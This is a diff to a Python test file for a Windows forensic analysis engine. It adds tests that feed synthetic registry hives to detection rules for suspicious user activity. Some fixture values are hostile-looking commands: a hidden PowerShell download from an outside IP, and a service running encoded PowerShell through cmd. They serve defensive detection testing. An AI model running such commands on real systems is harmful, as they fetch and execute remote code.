@@ -15,6 +15,7 @@ import test_engine_malware as _tm  # noqa: E402
 import cfbfix as CF  # noqa: E402
 import esefix as EF  # noqa: E402
 import shellfix as SF  # noqa: E402
+import uafix as UF  # noqa: E402
 import winfix as W  # noqa: E402
 from argus_core.engine.report import verify_report  # noqa: E402
 
@@ -286,6 +287,39 @@ class Windows(_ti.Investigate):
                                               EF.download_blob("https://docs.example/p", "application/pdf", "C:\\c\\r[1].pdf", "https://docs.example/r.pdf",
                                                                "C:\\Users\\alice\\Downloads\\r.pdf"))])])
         _, rep = self._go(db)
+        self.assertEqual([x["rule"] for x in rep["findings"] if x["rule"]], [])
+
+    def test_user_activity_ntuser(self):
+        hive = UF.ntuser([(UF.EXE_GUID, "C:\\Users\\bob\\Downloads\\PsExec64.exe", 2, W.ft(2024, 6, 1, 10)),
+                          (UF.EXE_GUID, "{374DE290-123F-4565-9164-39C4925E467B}\\invoice.exe", 1, W.ft(2024, 6, 1, 11)),
+                          (UF.EXE_GUID, "{1AC14E77-02E7-4E5D-B744-2EB1AE5198B7}\\notepad.exe", 9, W.ft(2024, 6, 1, 12))],
+                         ["powershell -w hidden -c iwr http://198.51.100.7/a -Password Hunter2pass", "notepad"])
+        ts, rep = self._go(hive)
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "registry_hive")
+        f = sorted((x["rule"], x["severity"]) for x in rep["findings"] if x["rule"] and x["rule"].startswith("useract"))
+        self.assertEqual(f, [("useract_dual_use_tool", "medium"), ("useract_runmru_suspicious", "medium"), ("useract_user_writable_program", "low")])
+        mru = next(x for x in rep["findings"] if x["rule"] == "useract_runmru_suspicious")
+        self.assertEqual(mru["basis"][0]["locator"], "RunMRU\\a")
+        self.assertNotIn("Hunter2pass", repr(rep))
+        self.assertTrue(all(x["explanation"]["catalogued"] for x in rep["findings"] if x["rule"]))
+        self.assertEqual(len([e for e in rep["timeline"] if e["kind"] == "win.userassist_run"]), 3)
+        self.assertTrue(any("UserAssist counts programs started from the Explorer shell" in w for w in rep["limitations"]))
+
+    def test_user_activity_system(self):
+        hive = UF.system([("S-1-5-21-1-2-3-1001", "\\Device\\HarddiskVolume3\\Users\\bob\\AppData\\Local\\Temp\\x.exe", W.ft(2024, 6, 1, 12)),
+                          ("S-1-5-21-1-2-3-1001", "\\Device\\HarddiskVolume3\\Windows\\System32\\svchost.exe", W.ft(2024, 6, 1, 13))],
+                         [("BTOBTO", "%COMSPEC% /c powershell -enc SQBFAFgA", 3), ("Updater", "C:\\ProgramData\\upd\\upd.exe", 2),
+                          ("Dnscache", "%SystemRoot%\\system32\\svchost.exe -k NetworkService", 2)])
+        _, rep = self._go(hive)
+        f = sorted((x["rule"], x["severity"]) for x in rep["findings"] if x["rule"] and x["rule"].startswith("useract"))
+        self.assertEqual(f, [("useract_service_script_host", "high"), ("useract_service_user_writable", "medium"), ("useract_user_writable_program", "low")])
+        svc = next(x for x in rep["findings"] if x["rule"] == "useract_service_script_host")
+        self.assertEqual(svc["basis"][0]["locator"], "ControlSet001\\Services\\BTOBTO\\ImagePath")
+        self.assertEqual(len([e for e in rep["timeline"] if e["kind"] == "win.bam_run"]), 2)
+
+    def test_user_activity_ordinary_is_quiet(self):
+        _, rep = self._go(UF.ntuser([(UF.EXE_GUID, "{1AC14E77-02E7-4E5D-B744-2EB1AE5198B7}\\notepad.exe", 9, W.ft(2024, 6, 1, 12))], ["notepad", "calc"],
+                                    ["C:\\Projects"]))
         self.assertEqual([x["rule"] for x in rep["findings"] if x["rule"]], [])
 
     def test_shellbags_admin_share(self):
